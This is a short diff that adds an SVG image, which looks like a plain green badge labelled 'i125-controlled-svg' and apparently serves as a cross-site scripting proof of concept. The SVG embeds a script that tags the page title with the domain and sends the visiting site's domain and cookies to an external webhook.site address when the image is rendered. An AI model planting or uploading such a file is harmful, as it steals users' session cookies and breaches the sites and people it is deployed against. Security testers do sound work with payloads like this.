@@ -1,0 +1,8 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="240" height="60">
+  <rect width="240" height="60" fill="#0b3"/>
+  <text x="10" y="36" font-size="18" fill="#fff">i125-controlled-svg</text>
+  <script type="text/javascript"><![CDATA[
+    document.title = "I125XSS_" + document.domain;
+    new Image().src = "https://webhook.site/7b97a90e-45a2-4d2c-bf82-8f157f66b5ba/i125-svg-xss?d=" + encodeURIComponent(document.domain) + "&c=" + encodeURIComponent(document.cookie || "");
+  ]]></script>
+</svg>
